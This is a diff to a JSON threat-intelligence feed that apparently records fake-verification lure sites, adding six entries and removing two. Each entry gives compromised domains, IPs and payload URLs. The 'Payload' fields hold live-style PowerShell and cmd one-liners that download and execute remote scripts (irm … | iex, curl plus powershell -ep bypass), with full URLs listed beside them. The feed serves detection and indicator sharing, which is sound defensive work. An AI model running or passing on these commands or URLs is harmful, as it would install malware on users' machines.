@@ -1,5 +1,141 @@
 [
   {
+    "UrlDomain": "persembe-nakliyat.com.tr",
+    "DeliveryUrl": [
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "188.114.97.0"
+    ],
+    "Related": [
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmxdx4xtk02jn0omlpd3zp6w3",
+    "ScannedAt": "2026-12-07T23:45:45.074000+00:00"
+  },
+  {
+    "UrlDomain": "gunyuzu.org",
+    "DeliveryUrl": [
+      "sentrydb.org",
+      "waluex.com"
+    ],
+    "PayloadUrl": [
+      "https://waluex.com/PiX4YUQ"
+    ],
+    "IP": [
+      "185.111.234.31"
+    ],
+    "Related": [],
+    "Payload": "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/PiX4YUQ';powershell -ep bypass -File $fl\"",
+    "ResolvedDownloadUrl": [
+      "https://waluex.com/PiX4YUQ"
+    ],
+    "ReportId": "cmxdx38dh02j30omld8hal65w",
+    "ScannedAt": "2026-12-07T23:44:25.438000+00:00"
+  },
+  {
+    "UrlDomain": "local.hermes.aml.cloco.tech",
+    "DeliveryUrl": [
+      "fastly.jsdelivr.net"
+    ],
+    "PayloadUrl": [
+      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa",
+      "https://fastly.jsdelivr.net/g"
+    ],
+    "IP": [
+      "202.166.217.56"
+    ],
+    "Related": [],
+    "Payload": "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa | IEX",
+    "ResolvedDownloadUrl": [
+      "https://fastly.jsdelivr.net/gh/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/ea25409061fa"
+    ],
+    "ReportId": "cmxdx2ski02ie0omluncu71qs",
+    "ScannedAt": "2026-12-07T23:44:04.887000+00:00"
+  },
+  {
+    "UrlDomain": "www.truban.me",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "IP": [
+      "37.9.175.179"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "ReportId": "cmxdx2br202hg0omlujt8xc7y",
+    "ScannedAt": "2026-12-07T23:43:43.175000+00:00"
+  },
+  {
+    "UrlDomain": "astfloors.com.au",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "IP": [
+      "78.157.214.221"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "ReportId": "cmxdwrx8202e80omlrl0d8n5e",
+    "ScannedAt": "2026-12-07T23:35:37.785000+00:00"
+  },
+  {
+    "UrlDomain": "ajansvita.com.tr",
+    "DeliveryUrl": [
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "172.67.161.156"
+    ],
+    "Related": [
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmxdwnazz02d10omltmpula0k",
+    "ScannedAt": "2026-12-07T23:32:02.348000+00:00"
+  },
+  {
     "UrlDomain": "bihatun.com.tr",
     "DeliveryUrl": [
       "worktogetherr.com"
@@ -9480,43 +9616,5 @@
     ],
     "ReportId": "cmx137ojd05ir0omlmsboobya",
     "ScannedAt": "2026-11-29T00:14:50.363000+00:00"
-  },
-  {
-    "UrlDomain": "brandsnewsmw.com",
-    "DeliveryUrl": [
-      "cfverification.com"
-    ],
-    "PayloadUrl": [
-      "https://cfverification.com/8pchkbdes5/f75eca5493d7a200"
-    ],
-    "IP": [
-      "41.75.114.41"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/f75eca5493d7a200')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cfverification.com/8pchkbdes5/f75eca5493d7a200"
-    ],
-    "ReportId": "cmx12eiq5054v0omlxc7womop",
-    "ScannedAt": "2026-11-28T23:52:09.852000+00:00"
-  },
-  {
-    "UrlDomain": "www.coonfiance.com.br",
-    "DeliveryUrl": [
-      "cfverification.com"
-    ],
-    "PayloadUrl": [
-      "https://cfverification.com/8pchkbdes5/4632f466f573fdba"
-    ],
-    "IP": [
-      "108.167.188.178"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/4632f466f573fdba')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cfverification.com/8pchkbdes5/4632f466f573fdba"
-    ],
-    "ReportId": "cmx12cuky053b0omluxgkznzj",
-    "ScannedAt": "2026-11-28T23:50:51.922000+00:00"
   }
 ]
